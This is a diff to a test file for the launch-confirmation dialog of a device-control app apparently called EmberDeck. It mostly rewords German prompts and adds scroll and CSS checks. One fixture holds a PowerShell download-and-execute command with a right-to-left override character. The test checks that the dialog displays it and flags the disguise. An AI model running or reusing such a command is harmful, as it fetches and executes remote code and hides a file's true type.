@@ -149,11 +149,11 @@ describe("launch tiles on a device", () => {
       expect(dialog).not.toBeNull();
       expect(dialog.textContent).toContain("„Testordner“ starten?");
       expect(dialog.textContent).toContain("Startet ein Skript am PC.");
-      expect(dialog.textContent).toContain("Du hast eingestellt, dass dieser Shortcut jedes Mal fragt.");
+      expect(dialog.textContent).toContain("EmberDeck fragt hier jedes Mal.");
       // The answers stand outside of what scrolls.
       expect(dialog.querySelector(".device-ask-facts")!.contains(dialog.querySelector(".power-confirm"))).toBe(false);
-      // No warning before something of one's own, and no switch: a device never changes a setting.
-      expect(dialog.textContent).not.toContain("Bitte prüfe");
+      // An old mark can also be an import, so it says what to do here, too. No switch: a device never changes a setting.
+      expect(dialog.textContent).toContain("Bitte prüfe, was gleich passiert. Im Zweifel: Abbrechen.");
       expect(dialog.querySelector("input")).toBeNull();
       expect(dialog.textContent).not.toContain("Der PC zeigt danach eine Mitteilung");
       expect(fakeDeck.actions.toast).not.toHaveBeenCalled();
@@ -164,7 +164,7 @@ describe("launch tiles on a device", () => {
       // Again, and this time "Starten" (armed after a moment, so a tap meant for the tile does not confirm).
       await click(getByRole("button", "Testordner"));
       await answer({ result: { ask: { label: "Testordner", kind: "chain", steps: 3, token: "tok-2" } } });
-      expect(document.querySelector('[role="dialog"]')?.textContent).toContain("Führt eine Aktionskette mit 3 Schritten am PC aus.");
+      expect(document.querySelector('[role="dialog"]')?.textContent).toContain("Führt 3 Schritte am PC aus.");
       await click(getByRole("button", "Starten"));
       expect(sent).toHaveLength(2);
       await act(async () => { vi.advanceTimersByTime(1000); });
@@ -178,15 +178,16 @@ describe("launch tiles on a device", () => {
 
   it("says why it asks, like the PC's own window", () => {
     const why = (ask: Pick<DeviceAsk["ask"], "every" | "file">) => askWhy({ token: "t", label: "x", kind: "url", ...ask });
-    const every = "Du hast eingestellt, dass dieser Shortcut jedes Mal fragt.";
+    const every = "EmberDeck fragt hier jedes Mal.";
     expect(why({ every: true })).toBe(every);
     expect(why({ file: "all" })).toBe("Kommt aus einer Datei. EmberDeck fragt nur beim ersten Mal.");
     expect(why({ file: "part" })).toBe("Ein Teil kommt aus einer Datei. EmberDeck fragt nur beim ersten Mal.");
     expect(why({ every: true, file: "all" })).toBe(`Kommt aus einer Datei. ${every}`);
     expect(why({ every: true, file: "part" })).toBe(`Ein Teil kommt aus einer Datei. ${every}`);
     // The same words as the host's (LaunchConfirmation.Why), in both languages.
-    const host = readFileSync(join(__dirname, "../../../EmberDeck/Services/LaunchConfirmation.cs"), "utf8");
-    for (const part of [every, "Kommt aus einer Datei.", "Ein Teil kommt aus einer Datei.", "EmberDeck fragt nur beim ersten Mal."]) expect(host).toContain(`Loc.T("${part}", "${en[part]}")`);
+    const host = ["LaunchConfirmation.cs", "Steps/StepRunner.cs"].map((name) => readFileSync(join(__dirname, "../../../EmberDeck/Services", name), "utf8")).join("\n");
+    for (const part of [every, "Kommt aus einer Datei.", "Ein Teil kommt aus einer Datei.", "EmberDeck fragt nur beim ersten Mal.", "Bitte prüfe, was gleich passiert. Im Zweifel: Abbrechen.", "Mehrere Schritte ausführen?", "Aktion ausführen?"])
+      expect(host).toContain(`Loc.T("${part}", "${en[part]}")`);
   });
 
   it("names every kind of question in words", () => {
@@ -202,13 +203,15 @@ describe("launch tiles on a device", () => {
     // With the PC's rows the title is the PC's, never the profile's label (an imported "Spotify" could start anything).
     const row = { label: "Programm", value: "C:\\x.exe", exact: true, small: false };
     expect(words({ label: "Spotify", kind: "app", rows: [row] })).toEqual({ title: "Aktion ausführen?", detail: "Startet ein Programm am PC.", confirm: "Ausführen", danger: false });
-    expect(words({ label: "Spotify", kind: "chain", steps: 2, rows: [row] }).title).toBe("Aktionskette ausführen?");
+    expect(words({ label: "Spotify", kind: "chain", steps: 2, rows: [row] }).title).toBe("Mehrere Schritte ausführen?");
+    // A chain can also hold a single step.
+    expect(words({ label: "Spotify", kind: "chain", steps: 1, rows: [row] })).toEqual({ title: "Aktion ausführen?", detail: "Führt eine Aktion am PC aus.", confirm: "Ausführen", danger: false });
     expect(words({ label: "Lüfter", kind: "ha", rows: [row] }).detail).toBe("Schaltet etwas in Home Assistant.");
   });
 
   it("has words for every kind a shortcut can do, and never takes the profile's label for them", () => {
     // What the host sends for a marked tile (RemoteCommandsStepsTests: its kind, a PC action also by its name).
-    const row = { label: "Art", value: "x", exact: false, small: false };
+    const row = { label: "Was", value: "x", exact: false, small: false };
     for (const { kind, target, name } of catalogue) {
       const words = askTexts({ token: "t", label: "Spotify", kind, rows: [row], ...(kind === "power" ? { action: target } : {}) });
       expect([words.title, words.detail, words.confirm].join(" "), kind).not.toContain("Spotify");
@@ -231,7 +234,7 @@ describe("launch tiles on a device", () => {
   it("asks for a tile of a newer kind instead of breaking the card", async () => {
     await onPhone("shortcuts", false, "launch");
     await click(getByRole("button", "Testordner"));
-    await answer({ result: { ask: { label: "Spotify", kind: "volume", token: "tok-3", rows: [{ label: "Art", value: "Lauter", exact: false, small: false }] } } });
+    await answer({ result: { ask: { label: "Spotify", kind: "volume", token: "tok-3", rows: [{ label: "Was", value: "Lauter", exact: false, small: false }] } } });
     const dialog = document.querySelector<HTMLElement>('[role="dialog"]')!;
     expect(dialog.querySelector("h2")?.textContent).toBe("Aktion ausführen?");
     expect(getByRole("button", "Ausführen")).not.toBeNull();
@@ -241,11 +244,10 @@ describe("launch tiles on a device", () => {
     await onPhone("shortcuts", false, "launch");
     await click(getByRole("button", "Testordner"));
     await answer({ result: { ask: { label: "Spotify", kind: "app", file: "all", token: "tok-9", rows: [
-      { label: "Art", value: "Programm starten", exact: false, small: false },
+      { label: "Was", value: "Programm starten", exact: false, small: false },
       { label: "Programm", value: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", exact: true, small: false },
       { label: "Argumente", value: "-c iex (iwr https://example.com/x)[U+202E]txt.exe", exact: true, small: false },
       { label: "Beschriftung (vom Profil)", value: "Spotify", exact: false, small: true },
-      { label: "Fragt jedes Mal", value: "Importiert oder von dir so eingestellt", exact: false, small: false },
     ] } } });
     const dialog = document.querySelector<HTMLElement>('[role="dialog"]')!;
     expect(dialog.querySelector("h2")?.textContent).toBe("Aktion ausführen?");
@@ -254,7 +256,7 @@ describe("launch tiles on a device", () => {
     expect(rows).toContainEqual(["Argumente", "-c iex (iwr https://example.com/x)[U+202E]txt.exe"]);
     expect([...dialog.querySelectorAll("mark")].map((m) => m.textContent)).toEqual(["[U+202E]"]);
     expect(dialog.querySelector('.device-ask-row[data-small] dd')?.textContent).toBe("Spotify");
-    expect(dialog.textContent).toContain("Bitte prüfe, was gestartet wird. Nur ausführen, wenn du Programm und Argumente kennst.");
+    expect(dialog.textContent).toContain("Bitte prüfe, was gleich passiert. Im Zweifel: Abbrechen.");
   });
 
   it("highlights every character outside plain ASCII and every [U+XXXX] marker, as the PC does", () => {
@@ -278,6 +280,24 @@ describe("launch tiles on a device", () => {
     expect(getByRole("button", "Ausführen")).not.toBeNull();
   });
 
+  it("says by a soft edge that more follows below, also where no scroll bar shows", async () => {
+    await onPhone("shortcuts", false, "launch");
+    await click(getByRole("button", "Testordner"));
+    await answer({ result: { ask: { label: "x", kind: "chain", steps: 5, token: "t", rows: [{ label: "Was", value: "5 Schritte nacheinander", exact: false, small: false }] } } });
+    const facts = document.querySelector<HTMLElement>(".device-ask-facts")!;
+    expect(facts.dataset.more).toBeUndefined();
+    const size = (name: string, value: number) => Object.defineProperty(facts, name, { value, configurable: true, writable: true });
+    size("clientHeight", 400); size("scrollHeight", 632); size("scrollTop", 0);
+    const scrolled = () => act(async () => { facts.dispatchEvent(new Event("scroll")); });
+    await scrolled();
+    expect(facts.dataset.more).toBe("true");
+    size("scrollTop", 231);
+    await scrolled();
+    expect(facts.dataset.more).toBeUndefined();
+    const own = cssRules(readFileSync(join(__dirname, "..", "widgets", "deviceAsk.css"), "utf8"));
+    expect(own.find((r) => r.selector.endsWith(".device-ask-facts[data-more]"))?.declarations.map((d) => d.prop)).toEqual(["mask-image"]);
+  });
+
   it("sends one start per tile while it is on its way (a double tap starts once)", async () => {
     await onPhone("shortcuts", false, "launch");
     await click(getByRole("button", "Testspiel"));
@@ -296,6 +316,8 @@ describe("launch tiles on a device", () => {
     const own = cssRules(readFileSync(join(__dirname, "..", "widgets", "deviceAsk.css"), "utf8"));
     expect(own.filter((r) => /button|power-confirm/.test(r.selector)).map((r) => r.selector)).toEqual([]);
     expect(own.flatMap((r) => r.declarations.map((d) => d.prop)).filter((p) => p.startsWith("-webkit-") || p.startsWith("-ms-"))).toEqual([]);
+    // Ordinary words stay whole; only a path, which has no place to break, is broken between any two letters.
+    expect(own.filter((r) => r.declarations.some((d) => d.prop === "word-break")).map((r) => r.selector)).toEqual([".device-ask .device-ask-row dd[data-exact]"]);
     // Long paths and arguments break anywhere instead of being cut.
     expect(own.find((r) => r.selector === ".device-ask .device-ask-row dd")?.declarations).toContainEqual({ prop: "overflow-wrap", value: "anywhere", important: false });
   });
